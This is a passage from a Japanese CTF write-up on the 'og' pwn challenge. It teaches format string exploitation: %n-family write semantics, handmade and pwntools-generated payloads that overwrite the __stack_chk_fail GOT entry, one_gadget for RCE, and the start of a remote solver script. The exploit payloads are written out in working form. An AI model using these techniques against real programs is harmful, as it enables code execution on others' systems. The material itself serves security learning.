+<p>まずは GOT オーバーライドで脆弱性のある  go 関数の再実行に使えそうな対象を特定します。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240607221710176.png" alt="image-20240607221710176"></p>
+<p>この中だと、Canary が破壊された場合に呼び出される <code>__stack_chk_fail</code> のオーバーライドを行うことで go 関数の再実行と BoF が発生した場合にプロセスが終了されないようにするための改ざんを同時に行えそうです。</p>
+<p>FSB の悪用で GOT オーバーライドを行うためには、pwntools の fmtstr_payload を使用するのが便利です。</p>
+<p>しかし、我々の目指す先はスクリプトキディではないので、今回はハンドメイドしたペイロードで FSB を悪用した GOT オーバーライドを実践しましょう。</p>
+<p>前の項でまとめた通り、FSB でメモリアドレス内の値を書き換えるには <code>%n</code> フォーマッタを使用します。</p>
+<p>これは、引数のポインタアドレスに printf が %n を見つけるまでに出力した文字数を格納することができるフォーマッタです。</p>
+<p>例えば以下のコードを実行すると、ABCD の次の行に 5 という表示が出力されます。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;stdio.h&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-function)">main</span>() {
+    <span style="color:var(--astro-code-token-keyword)">char*</span> buf[<span style="color:var(--astro-code-token-constant)">10</span>];
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"ABCDE</span><span style="color:var(--astro-code-token-constant)">%n</span><span style="color:var(--astro-code-token-string-expression)">\n"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> </span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">buf)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%d</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> buf[</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-function)">])</span>;
+    <span style="color:var(--astro-code-token-keyword)">return</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+}
+</code></pre>
+<p>これは、<code>ABCDE%n\n</code> によって、<code>%n</code> の前に出力した文字数である 5 を buf 変数のアドレスに格納したためです。</p>
+<p>このフォーマッタを応用することで、FSB で指定したポインタのアドレス任意のバイト値を書き込むことができます。</p>
+<p>より柔軟にメモリの書き換えを行うため、いくつかのテクニックを使用できます。</p>
+<p>まずは、<code>%100c</code> のようなフォーマッタを利用する方法です。</p>
+<p><code>%100c</code> のようなフォーマッタを使うと、実際に 100 文字を引数として printf 系関数に与えなくても、指定したサイズ分の余白を表示させることで <code>%100c%n</code> のようなより短い記法で特定の値を書き込むことができます。</p>
+<p>実際に以下のコードを実行すると、変数 buf の値は 100 に書き換えられることを確認できます。(<code>%100c</code> のフォーマッタの分も追加の引数が必要な点に注意します)</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;stdio.h&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-function)">main</span>() {
+    <span style="color:var(--astro-code-token-keyword)">int</span> buf <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%100c%n</span><span style="color:var(--astro-code-token-string-expression)">\n"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-constant)">NULL</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">buf)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%d</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> buf)</span>;
+    <span style="color:var(--astro-code-token-keyword)">return</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+}
+</code></pre>
+<p>また、<code>%hhn</code> とすることで Byte、<code>%hn</code> で Short、<code>%n</code> で int としてそれぞれ 1、2、4 バイトずつ書き込みを行うことができるようです。</p>
+<p>このあたりを詳細に確認できる情報は見つかりませんでしたが、恐らく printf 関数の以下の箇所で定義されているキャストで実現していそうです。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">case <span style="color:var(--astro-code-token-string-expression)">'n'</span>:
+    ptr <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">va_arg</span>(ap<span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-keyword)">void</span> <span style="color:var(--astro-code-token-keyword)">*</span>);
+    <span style="color:var(--astro-code-token-keyword)">if</span>(flags <span style="color:var(--astro-code-token-keyword)">&amp;</span> LONGLONGFLAG)
+        <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">long</span> <span style="color:var(--astro-code-token-keyword)">long</span> <span style="color:var(--astro-code-token-keyword)">*</span>)ptr <span style="color:var(--astro-code-token-keyword)">=</span> chars_written;
+    <span style="color:var(--astro-code-token-keyword)">else</span> <span style="color:var(--astro-code-token-keyword)">if</span>(flags <span style="color:var(--astro-code-token-keyword)">&amp;</span> LONGFLAG)
+        <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">long</span> <span style="color:var(--astro-code-token-keyword)">*</span>)ptr <span style="color:var(--astro-code-token-keyword)">=</span> chars_written;
+    <span style="color:var(--astro-code-token-keyword)">else</span> <span style="color:var(--astro-code-token-keyword)">if</span>(flags <span style="color:var(--astro-code-token-keyword)">&amp;</span> HALFHALFFLAG)
+        <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">signed</span> <span style="color:var(--astro-code-token-keyword)">char</span> <span style="color:var(--astro-code-token-keyword)">*</span>)ptr <span style="color:var(--astro-code-token-keyword)">=</span> chars_written;
+    <span style="color:var(--astro-code-token-keyword)">else</span> <span style="color:var(--astro-code-token-keyword)">if</span>(flags <span style="color:var(--astro-code-token-keyword)">&amp;</span> HALFFLAG)
+        <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">short</span> <span style="color:var(--astro-code-token-keyword)">*</span>)ptr <span style="color:var(--astro-code-token-keyword)">=</span> chars_written;
+    <span style="color:var(--astro-code-token-keyword)">else</span> <span style="color:var(--astro-code-token-keyword)">if</span>(flags <span style="color:var(--astro-code-token-keyword)">&amp;</span> SIZETFLAG)
+        <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">size_t</span> <span style="color:var(--astro-code-token-keyword)">*</span>)ptr <span style="color:var(--astro-code-token-keyword)">=</span> chars_written;
+    <span style="color:var(--astro-code-token-keyword)">else</span> 
+        <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-keyword)">*</span>)ptr <span style="color:var(--astro-code-token-keyword)">=</span> chars_written;
+    <span style="color:var(--astro-code-token-keyword)">break</span>;
+</code></pre>
+<p>参考：<a href="https://android.googlesource.com/kernel/lk/+/9d564f1bd646819a9824c5a55c73521cb4f8fb81/lib/libc/printf.c">lib/libc/printf.c - kernel/lk - Git at Google</a></p>
+<p>実際に以下のようなコードを使って確かめてみると、<code>%hhn</code> を使用した場合は buf の下位 1 バイトのみが、<code>%hn</code> を使用した場合は下位 2 バイトのみが、そして <code>%n</code> を使用する場合はすべての値が書き換えられることを確認できます。</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;stdio.h&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-function)">main</span>() {
+    <span style="color:var(--astro-code-token-comment)">// 0xFFF -&gt; 0xFF</span>
+    <span style="color:var(--astro-code-token-keyword)">int</span> buf <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">0DDDDDDD</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%4095c%hhn</span><span style="color:var(--astro-code-token-string-expression)">\n"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-constant)">NULL</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">buf)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%x</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> buf)</span>;
+    
+    <span style="color:var(--astro-code-token-comment)">// 0xFFFFF -&gt; 0xFFFF</span>
+    buf <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">0DDDDDDD</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%1048575c%hn</span><span style="color:var(--astro-code-token-string-expression)">\n"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-constant)">NULL</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">buf)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%x</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> buf)</span>;
+    
+    <span style="color:var(--astro-code-token-comment)">// 0xFFFFFFFF</span>
+    buf <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">0DDDDDDD</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%268435455c%n</span><span style="color:var(--astro-code-token-string-expression)">\n"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-constant)">NULL</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">buf)</span>;
+    <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%x</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> buf)</span>;
+
+    <span style="color:var(--astro-code-token-keyword)">return</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+}
+</code></pre>
+<p>また、このコードを実行してみるとわかる通り、最後の <code>printf("%268435455c%n\n",NULL,&amp;buf);</code> を実行する際には膨大なサイズの余白が出力されます。</p>
+<p>このような操作をリモート端末に対して行うと、数百 MB ~ 数 GB 以上のサイズのデータ通信が発生することになり、ネットワーク負荷やペイロードの送信遅延によって攻撃が失敗する可能性があります。</p>
+<p>そのため、FSB の悪用に使用可能な入力サイズの制限などの理由がない限り、メモリの置き換えを行う場合は short や byte サイズでの書き換えを行う方がよいようです。</p>
+<p>※ pwntools の fmtstr_payload の <code>write_size</code> はデフォルトで Byte が設定されているようです。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">fmtstr_payload</span>(<span style="color:var(--astro-code-token-parameter)">offset</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">writes</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">numbwritten</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">write_size</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">'byte'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">write_size_max</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">'long'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">overflows</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">strategy</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">"small"</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">badbytes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">frozenset</span><span style="color:var(--astro-code-token-punctuation)">(),</span> <span style="color:var(--astro-code-token-parameter)">offset_bytes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">no_dollars</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">False</span>)
+</code></pre>
+<p>それでは実際に、<code>__stack_chk_fail</code> の GOT オーバーライドによって、Canary が破壊された場合に go 関数が呼び出されるようにペイロードを作成してみましょう。</p>
+<p><code>__stack_chk_fail</code> の GOT が指すアドレスは 0x404018 であり、go 関数の呼び出しアドレスは 0x401196 です。</p>
+<p>そこで、まずは以下のペイロードを試してみることにします。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">%4198806c%8$n\x90\x90\x90\x18@@\x00\x00\x00\x00\x00</span>
+</code></pre>
+<p>このペイロードは、<code>&lt;0x401196 バイト分の余白&gt; + &lt;第 7 引数のスタックが保持するポインタアドレスに int 値として書き込み&gt; + &lt;スタック調整のパディング&gt; + p64(0x401196) の値</code> で構成されています。</p>
+<p>このペイロードをバイナリに送り込むと、実際に <code>__stack_chk_fail</code> の GOT が指すアドレスを 0x401196 に改ざんできたことがわかります。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240609200650367.png" alt="image-20240609200650367"></p>
+<p>しかし、前述の通りこのペイロードでは 0x404018 バイト分のデータを出力することになります。</p>
+<p>そのため、次は Byte や Short 単位でこのメモリアドレスを改ざんするようにペイロードを工夫してみます。</p>
+<p>以下の Python スクリプトで生成したペイロードを送り込むと、先ほどと同じように  <code>__stack_chk_fail</code> の GOT が指すアドレスを 0x401196 に改ざんできました。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%17c</span><span style="color:var(--astro-code-token-string-expression)">%12$hhn</span><span style="color:var(--astro-code-token-constant)">%47c</span><span style="color:var(--astro-code-token-string-expression)">%13$hhn</span><span style="color:var(--astro-code-token-constant)">%86c</span><span style="color:var(--astro-code-token-string-expression)">%11$hhn"</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"\x90"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">7</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">404018</span><span style="color:var(--astro-code-token-punctuation)">)</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">404019</span><span style="color:var(--astro-code-token-punctuation)">)</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">40401a</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+</code></pre>
+<p>このペイロードでは、<code>%17c%12$hhn</code> で 0x404019 に 0x11 を、<code>%47c%13$hhn%</code> で 0x40401a に 0x40 を、<code>%86c%11$hhn</code> で  0x404018 に 0x96 を書き込んでいます。</p>
+<p><code>%n</code> フォーマッタでは、その printf 関数が出力した文字数に応じて書き込む値が変化するため、書き込む値が小さい順から、その差分を取っていく形で書き込み順序と %c で出力する値を決定しています。</p>
+<p>そのため、Byte サイズの書き込みを行う場合には、printf 関数が出力するデータ量は 0xFF(+α) 程度に抑えることができます。</p>
+<p>また、以下のスクリプトで生成したペイロードでは、<code>%hn</code> を使用して Short 単位でメモリアドレスを書き換えることでも、GOT オーバーライドを行うことができます。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%64c</span><span style="color:var(--astro-code-token-string-expression)">%10$hn</span><span style="color:var(--astro-code-token-constant)">%4438c</span><span style="color:var(--astro-code-token-string-expression)">%9$hn"</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"\x90"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">3</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">404018</span><span style="color:var(--astro-code-token-punctuation)">)</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">40401a</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+</code></pre>
+<p>ここでは、<code>%64c%10$hn</code> で 0x40401a に 0x0040 を、<code>%4438c%9$hn</code> で 0x404018 に 0x1196 を書き込むことでオーバーライドを行っています。</p>
+<p>Short 単位で書き込む場合も、Byte の場合と同じく書き込む値が小さい順から、その差分を取っていく形で書き込み順序と %c で出力する値を決定しています。</p>
+<p>これで、FSB を悪用した GOT オーバーライドのためのペイロードをハンドメイドできるようになりました。</p>
+<p>とはいえ、実際に CTF の問題を解く場合には、もっと簡単にペイロードを作成したいと思います。</p>
+<p>そこで、最後に先ほど紹介した pwntools の fmtstr_payload 関数を使います。</p>
+<p>fmtstr_payload 関数は以下のデフォルト引数を取るように定義されています。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">fmtstr_payload</span>(<span style="color:var(--astro-code-token-parameter)">offset</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">writes</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">numbwritten</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">write_size</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">'byte'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">write_size_max</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">'long'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">overflows</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">strategy</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">"small"</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">badbytes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">frozenset</span><span style="color:var(--astro-code-token-punctuation)">(),</span> <span style="color:var(--astro-code-token-parameter)">offset_bytes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-parameter)">no_dollars</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">False</span>)
+</code></pre>
+<p>そのため、ユーザは offset(フォーマッタで参照可能な最上位のスタックアドレスの位置) と writes(書き換えたいアドレスと値の組み合わせを定義した辞書) を引数に与えるだけで、簡単に FSB を悪用することができます。</p>
+<p>すでに確認している通り、今回のバイナリで FSB を悪用する場合にアクセス可能な最上位のスタックの offset は 6 です。</p>
+<p>そして、<code>__stack_chk_fail</code> の GOT が指すアドレスは 0x404018 であり、go 関数の呼び出しアドレスは 0x401196 です。</p>
+<p>以上の情報から、以下のスクリプトで簡単に GOT オーバーライドのためのペイロードを作成できます。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-function)">fmtstr_payload</span><span style="color:var(--astro-code-token-punctuation)">(offset</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">6</span><span style="color:var(--astro-code-token-punctuation)">, writes</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-punctuation)">{elf.got[</span><span style="color:var(--astro-code-token-string-expression)">"__stack_chk_fail"</span><span style="color:var(--astro-code-token-punctuation)">]:</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">401196</span><span style="color:var(--astro-code-token-punctuation)">})</span>
+</code></pre>
+<p>このスクリプトを実行すると、以下のペイロードが作成されます。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">'</span><span style="color:var(--astro-code-token-constant)">%150c</span><span style="color:var(--astro-code-token-string-expression)">%11$lln</span><span style="color:var(--astro-code-token-constant)">%123c</span><span style="color:var(--astro-code-token-string-expression)">%12$hhn</span><span style="color:var(--astro-code-token-constant)">%47c</span><span style="color:var(--astro-code-token-string-expression)">%13$hhnaaaab\x18@@\x00\x00\x00\x00\x00\x19@@\x00\x00\x00\x00\x00\x1a@@\x00\x00\x00\x00\x00'</span>
+</code></pre>
+<p>このペイロードでは、最初に <code>%150c%11$lln</code> で 0x96 を 0x404018 に書き込んでいます。</p>
+<p>fmtstr_payload の write_size がデフォルトなのに <code>%lln</code> を使用しているのは、恐らく 0x96 を long long 型として書き込むことで、対象メモリの他の余計なデータをフラッシュするための工夫だと考えられます。</p>
+<p>また、fmtstr_payload で作成したペイロードでは、先ほどハンドメイドしたペイロードのように書き込む値が小さい順に並び替えるようなことはせず、0x404018 から 0x40401a まで、順に 1 バイトずつ書き込みを行っているようです。</p>
+<p>これは恐らく、<code>%hhn</code> で書き込む際に下位 1 バイト以外は無視できる性質を利用していると考えられます。</p>
+<p>そのため、以下のように最初に 0x96 を書き込んだ場合でも、0x111 や 0x140 になるように追加の出力を行うことで、実質的に 0x96、0x11、0x40 を順に書き込むことができるようになっています。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240609222154782.png" alt="image-20240609222154782"></p>
+<p>このように洗練されたスクリプトが出力するようペイロードを自分で作成したペイロードと比較して見るのも、ツール側の工夫を感じられて学びがあると思います。</p>
+<h3 id="解法-1onegadget-で-shell-を取得する">解法 1：OneGadget で Shell を取得する</h3>
+<p>FSB で libc のベースアドレスのリークと GOT オーバーライドに成功したので、この問題の Shell を獲得することができます。</p>
+<p>この 2 つのテクニックを使用して Shell を取得するため、詳解セキュリティコンテストでも紹介されている one_gadget を使用して one-gadget RCE を行います。</p>
+<p>参考：<a href="https://github.com/david942j/one_gadget">david942j/one_gadget: The best tool for finding one gadget RCE in libc.so.6</a></p>
+<p>まずは、与えられた Dockerfile を使用してビルドしたコンテナから、問題サーバと同じバージョンの libc.so.6 ファイル(<code>/srv/usr/lib/x86_64-linux-gnu/libc.so.6</code>)をローカル端末にコピーしておきます。</p>
+<p>そして、以下のコマンドを実行して one-gadget RCE のアドレスを特定します。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-comment)"># sudo gem install one_gadget</span>
+<span style="color:var(--astro-code-token-function)">one_gadget</span> <span style="color:var(--astro-code-token-string)">./libc.so.6</span>
+</code></pre>
+<p>このコマンドを実行すると、以下のような出力をえることができました。</p>
+<p><img src="/media/2024-06-04-ctf-pwn-og/image-20240610000108947.png" alt="image-20240610000108947"></p>
+<p>FSB による libc アドレスのリークと GOT オーバーライド、そしてこの OneGadget  を使用して以下の Solver を作成することで Shell を取得できます。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">from</span> pwn <span style="color:var(--astro-code-token-keyword)">import</span> <span style="color:var(--astro-code-token-keyword)">*</span>
+
+<span style="color:var(--astro-code-token-comment)"># Set target</span>
+TARGET_PATH <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"./og"</span>
+elf <span style="color:var(--astro-code-token-keyword)">=</span> context<span style="color:var(--astro-code-token-punctuation)">.</span>binary <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">ELF</span><span style="color:var(--astro-code-token-punctuation)">(TARGET_PATH)</span>
+
+<span style="color:var(--astro-code-token-comment)"># target = process(TARGET_PATH)</span>
+target <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">remote</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"challs.actf.co"</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-constant)">31312</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+<span style="color:var(--astro-code-token-comment)"># Exploit</span>
+<span style="color:var(--astro-code-token-comment)"># First stage</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"Enter your name: "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%64c</span><span style="color:var(--astro-code-token-string-expression)">%11$hn</span><span style="color:var(--astro-code-token-constant)">%4438c</span><span style="color:var(--astro-code-token-string-expression)">%10$hn%15$p"</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"\x90"</span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-constant)">5</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">404018</span><span style="color:var(--astro-code-token-punctuation)">)</span> <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">40401a</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">sendline</span><span style="color:var(--astro-code-token-punctuation)">(payload)</span>
+
+r <span style="color:var(--astro-code-token-keyword)">=</span> target<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">recvuntil</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">b</span><span style="color:var(--astro-code-token-string-expression)">"Enter your name: "</span><span style="color:var(--astro-code-token-punctuation)">)</span>
